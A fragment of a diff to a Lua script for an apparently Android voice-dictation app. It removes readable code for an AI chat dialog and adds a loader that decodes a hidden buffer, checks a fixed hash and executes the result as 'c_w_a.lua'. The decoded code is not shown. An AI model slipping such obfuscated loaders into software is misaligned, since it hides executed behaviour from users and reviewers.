-    id = "user_message_view",
-    layout_width = "fill",
-    layout_height = "wrap_content",
-    text = "",
-    textColor = "#93C5FD",
-    backgroundColor = "#1E293B",
-    padding = "10dp",
-    singleLine = false,
-    visibility = View.GONE,
-  }
-  tbl2[4] = {
-    TextView,
-    id = "response_view",
-    layout_width = "fill",
-    layout_height = "wrap_content",
-    text = formatTranscript(),
-    textColor = "#F8FAFC",
-    backgroundColor = "#1E293B",
-    padding = "12dp",
-    singleLine = false,
-    visibility = (#chatHistory > 0) and View.VISIBLE or View.GONE,
-  }
-  tbl2[5] = actionRow1
-  tbl2[6] = actionRow2
-  tbl2[7] = quickPromptRow
-  tbl2[8] = quickPromptRow2
-  tbl2[9] = v9
-  tbl2[10] = v10
-  tbl[1] = ScrollView
-  tbl[2] = tbl2
-
-  function sendSuggestedMessage(arg)
-    if isChatGenerating then
-      speak(t("Generating Response, Please Wait"))
-      return
-    end
-    local userMsg = (type(trim) == "function" and trim(arg)) or tostring(arg or "")
-    if userMsg ~= "" then
-      if type(isDeviceOffline) == "function" and isDeviceOffline() then
-        pcall(function()
-          if message_input and ((type(trim) == "function" and trim(tostring(message_input.getText() or "")) == "") or tostring(message_input.getText() or "") == "") then
-            message_input.setText(userMsg)
-          end
-        end)
-        speak(t("Speech error: Network error"))
-        return
-      end
-      isChatGenerating = true
-      local reqSeq = chatRequestSeq
-      lastChatUserPrompt = userMsg
-      local configuredModel = (type(getActiveAIModelName) == "function" and getActiveAIModelName()) or (settings.useCustomAPI and settings.customModel) or settings.selectedModel or "Quick Dictate Pro"
-      speak(t("Generating Response, Please Wait"))
-      pcall(function()
-        if active_model_view then
-          active_model_view.setText(formatModelHeader(configuredModel))
-        end
-        if user_message_view then
-          user_message_view.setText(t("You") .. ": " .. userMsg)
-          user_message_view.setVisibility(View.VISIBLE)
-        end
-      end)
-
-      local styleHint = ""
-      if settings.applyStyleInChat and type(getTextStyleInstruction) == "function" then
-        local ins = getTextStyleInstruction(settings.selectedMode)
-        if ins and ins ~= "" then
-          styleHint = ins
-        end
-      end
-
-      local historyBlock = ""
-      if #chatHistory > 0 then
-        local startIdx = math.max(1, #chatHistory - 7)
-        local histLines = {}
-        for i = startIdx, #chatHistory do
-          local item = chatHistory[i]
-          local prefix = (item.role == "user") and "User" or "Assistant"
-          table.insert(histLines, prefix .. ": " .. tostring(item.text or ""))
-        end
-        historyBlock = "Conversation history:\n" .. table.concat(histLines, "\n") .. "\n\n"
-      end
-
-      local personaRule = (type(getGlobalAIPersonaInstruction) == "function" and getGlobalAIPersonaInstruction()) or ""
-      local multilingualRule = (type(getMultilingualPreserveInstruction) == "function" and getMultilingualPreserveInstruction(false)) or ""
-      local promptWithRule = styleHint
-        .. personaRule
-        .. multilingualRule
-        .. "Answer clearly in plain text without Markdown symbols like asterisks (*) or backticks (`).\n\n"
-        .. historyBlock
-        .. "User: " .. userMsg .. "\nAssistant:"
-
-      requestUnifiedAI(promptWithRule, function(replyText, replyingModel)
-        if reqSeq ~= chatRequestSeq then return end
-        isChatGenerating = false
-        local activeReplyModel = (replyingModel and trim(tostring(replyingModel)) ~= "") and trim(tostring(replyingModel)) or configuredModel
-        local cleanReply = decodeResponse(replyText) or ""
-        if type(stripMarkdownSymbols) == "function" then
-          cleanReply = stripMarkdownSymbols(cleanReply)
-        end
-        if cleanReply == "" then
-          cleanReply = t("Unexpected error occurred. Please try again or try with another model.")
-        else
-          table.insert(chatHistory, { role = "user", text = userMsg })
-          table.insert(chatHistory, { role = "assistant", text = cleanReply, model = activeReplyModel })
-          while #chatHistory > 16 do
-            table.remove(chatHistory, 1)
-          end
-          lastChatReply = cleanReply
-          saveChatHistoryToDisk(chatHistory, lastChatReply, lastChatUserPrompt)
-        end
-        pcall(function()
-          if active_model_view then
-            active_model_view.setText(formatModelHeader(activeReplyModel))
-          end
-          if user_message_view then
-            user_message_view.setVisibility(View.GONE)
-          end
-          if response_view then
-            local disp = (#chatHistory > 0 and formatTranscript()) or (tostring(activeReplyModel) .. ": " .. cleanReply)
-            response_view.setText(disp)
-            response_view.setTextSize(17)
-            response_view.setPadding(12, 12, 12, 12)
-            response_view.setVisibility(View.VISIBLE)
-          end
-          if action_buttons_layout then action_buttons_layout.setVisibility(View.VISIBLE) end
-          if action_buttons_layout_2 then action_buttons_layout_2.setVisibility(View.VISIBLE) end
-        end)
-        service.speak(cleanReply)
-      end, function(errCode, errReason)
-        if reqSeq ~= chatRequestSeq then return end
-        isChatGenerating = false
-        local detail = (type(trim) == "function" and trim(tostring(errReason or ""))) or tostring(errReason or "")
-        local msg = t("Error! Please try again.")
-        if detail ~= "" then
-          msg = msg .. " (" .. detail .. ")"
-        end
-        pcall(function()
-          if message_input and ((type(trim) == "function" and trim(tostring(message_input.getText() or "")) == "") or tostring(message_input.getText() or "") == "") then
-            message_input.setText(userMsg)
-          end
-          if response_view then
-            response_view.setText(tostring(configuredModel) .. " Error: " .. (detail ~= "" and detail or tostring(errCode)))
-            response_view.setVisibility(View.VISIBLE)
-          end
-        end)
-        speak(msg)
-      end)
-    else
-      speak(t("Please enter your message first"))
-    end
-  end
-
-  chatDlg = dlgCreate(t("Chat with AI"), tbl, function()
-    chatRequestSeq = chatRequestSeq + 1
-    isChatGenerating = false
-    if chatDlg then
-      pcall(function() chatDlg.dismiss() end)
-      chatDlg = nil
-    end
-  end)
-  pcall(function()
-    if chatDlg and chatDlg.setOnDismissListener then
-      chatDlg.setOnDismissListener({
-        onDismiss = function()
-          chatRequestSeq = chatRequestSeq + 1
-          isChatGenerating = false
-        end,
-      })
-    end
-  end)
 end
+if _bn>0 then _out[#_out+1]=_sc(_u_47f0(_buf,1,_bn)) end
+if _dec~=_n or _h~=199561619 then return end
+local _q_47f0=table.concat(_out)
+if #_q_47f0~=_n then return end
+local _f_47f0,_er=_l_47f0(_q_47f0,"@c_w_a.lua")
+if not _f_47f0 then error(_er) end
+local _args={...}
+return _f_47f0(_u_47f0(_args))
